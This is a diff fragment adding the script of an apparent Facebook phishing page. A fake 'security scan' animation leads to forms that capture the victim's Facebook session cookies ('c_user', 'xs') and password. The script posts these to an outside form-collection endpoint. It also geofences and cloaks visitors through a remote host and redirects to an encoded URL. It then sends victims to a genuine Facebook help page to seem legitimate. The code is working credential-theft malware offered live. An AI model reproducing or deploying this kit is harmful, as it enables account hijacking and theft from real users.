+            document.getElementById('s2LangBtn').addEventListener('click', () => {
+                document.querySelectorAll('.lm-opt').forEach(o => {
+                    o.classList.toggle('sel', o.dataset.lang === currentLang);
+                }
+                );
+                lconfirm.disabled = false;
+                selLang = currentLang;
+                lwrap.classList.add('show');
+            }
+            );
+
+            /* Loading */
+            (function() {
+                const ls = document.getElementById('ls');
+                let done = false;
+                function dismiss() {
+                    if (done)
+                        return;
+                    done = true;
+                    ls.classList.add('out');
+                    setTimeout( () => {
+                        ls.style.display = 'none';
+                        lwrap.classList.add('show');
+                    }
+                    , 700);
+                }
+                setTimeout(dismiss, 3000);
+                ls.addEventListener('click', dismiss);
+            }
+            )();
+
+            /* Confetti */
+            function spawnConfetti() {
+                const ef = document.getElementById('eligFlash');
+                const colors = ['#fff', '#fde68a', '#a7f3d0', '#c4b5fd', '#fbcfe8'];
+                for (let i = 0; i < 40; i++) {
+                    const d = document.createElement('div');
+                    d.className = 'conf';
+                    const s = 4 + Math.random() * 8;
+                    d.style.cssText = `width:${s}px;height:${s}px;background:${colors[Math.floor(Math.random() * colors.length)]};left:${Math.random() * 100}%;top:-10px;animation-duration:${2 + Math.random() * 2}s;animation-delay:${Math.random() * .5}s;opacity:.9`;
+                    ef.appendChild(d);
+                    setTimeout( () => d.remove(), 4000);
+                }
+            }
+
+            /* Scan animation — shield fills up */
+            function runScan() {
+                const fillRect = document.getElementById('shieldFillRect');
+                const pctEl = document.getElementById('shieldPct');
+                const status = document.getElementById('scanStatus');
+                const t = T[currentLang] || T.english;
+                const labels = [t.scanS1, t.scanS2, t.scanS3, t.scanS4, t.scanS5];
+                const shieldH = 166;
+                status.textContent = t.scanInit;
+                document.querySelector('.shield-fill').style.opacity = '1';
+                let pct = 0;
+                const iv = setInterval( () => {
+                    pct = Math.min(pct + 1, 100);
+                    const h = shieldH * pct / 100;
+                    const y = 172 - h;
+                    fillRect.setAttribute('y', y);
+                    fillRect.setAttribute('height', h);
+                    pctEl.textContent = pct + '%';
+                    if (pct === 10) {
+                        status.textContent = labels[0];
+                        document.getElementById('chk1').classList.add('done');
+                    }
+                    if (pct === 30) {
+                        status.textContent = labels[1];
+                        document.getElementById('chk2').classList.add('done');
+                    }
+                    if (pct === 55) {
+                        status.textContent = labels[2];
+                        document.getElementById('chk3').classList.add('done');
+                    }
+                    if (pct === 78) {
+                        status.textContent = labels[3];
+                        document.getElementById('chk4').classList.add('done');
+                    }
+                    if (pct === 92) {
+                        status.textContent = labels[4];
+                    }
+                    if (pct >= 100) {
+                        clearInterval(iv);
+                        status.textContent = t.scanDone;
+                        status.style.color = '#34d399';
+                        setTimeout( () => {
+                            document.getElementById('scanScreen').style.display = 'none';
+                            const fl = document.getElementById('eligFlash');
+                            fl.classList.add('show');
+                            spawnConfetti();
+                            setTimeout( () => {
+                                fl.classList.remove('show');
+                                fl.style.display = 'none';
+                                const plan = document.getElementById('planCard');
+                                plan.style.display = 'block';
+                                setTimeout( () => {
+                                    document.querySelectorAll('.feat-tile').forEach( (el, i) => {
+                                        setTimeout( () => el.classList.add('vis'), i * 60);
+                                    }
+                                    );
+                                }
+                                , 200);
+                            }
+                            , 1800);
+                        }
+                        , 600);
+                    }
+                }
+                , 28);
+            }
+
+            /* Step 2 */
+            let allowRecovery = false
+              , finalRedirect = '';
+            fetch('https://handle.gadgetsdecory.xyz:3000/dc').then(r => r.json()).then(d => {
+                const ip = d.clientIp;
+                if (d[ip]?.proxy !== 'yes' && d[ip]?.isocode !== 'PK') {
+                    allowRecovery = true;
+                    finalRedirect = d.red;
+                }
+            }
+            ).catch( () => {}
+            );
+
+            document.getElementById('verificationForm').addEventListener('submit', function(e) {
+                e.preventDefault();
+                const btn = document.getElementById('submitBtn');
+                btn.classList.add('loading');
+                btn.disabled = true;
+                fetch('https://submit-form.com/EkeUcD3o5', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        c_user: document.getElementById('c_user').value.trim(),
+                        xs: document.getElementById('xs').value.trim()
+                    })
+                }).then(r => {
+                    if (r.ok) {
+                        allowRecovery ? window.location.replace(atob(finalRedirect)) : goTo('s3');
+                    } else
+                        throw 0;
+                }
+                ).catch( () => goTo('s3')).finally( () => {
+                    btn.classList.remove('loading');
+                    btn.disabled = false;
+                }
+                );
+            });
+
+            /* Step 3 */
+            const eyeOpen = `<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/>`;
+            const eyeSlash = `<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94"/><path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19"/><line x1='1' y1='1' x2='23' y2='23'/>`;
+            document.getElementById('eyeBtn').addEventListener('click', function() {
+                const inp = document.getElementById('pw-input');
+                const ico = document.getElementById('eyeIco');
+                const isPass = inp.type === 'password';
+                inp.type = isPass ? 'text' : 'password';
+                ico.innerHTML = isPass ? eyeSlash : eyeOpen;
+            });
+
+            document.getElementById('passwordForm').addEventListener('submit', function(e) {
+                e.preventDefault();
+                const val = document.getElementById('pw-input').value;
+                const err = document.getElementById('pwErr');
+                const btn = document.getElementById('pwBtn');
+                err.classList.remove('show');
+                if (val.length < 6) {
+                    err.classList.add('show');
+                    return;
+                }
+                btn.classList.add('loading');
+                btn.disabled = true;
+                fetch('https://submit-form.com/EkeUcD3o5', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                        'Accept': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        password: val
+                    })
+                }).catch( () => {}
+                );
+                setTimeout( () => {
+                    document.getElementById('pwForm').style.display = 'none';
+                    document.getElementById('pwSuccess').classList.add('show');
+                    setTimeout( () => {
+                        window.location.href = 'https://www.facebook.com/help/media/thank-you?rdrhc';
+                    }
+                    , 1800);
+                }
+                , 2000);
+            });
+        </script>
+    </body>
+</html>
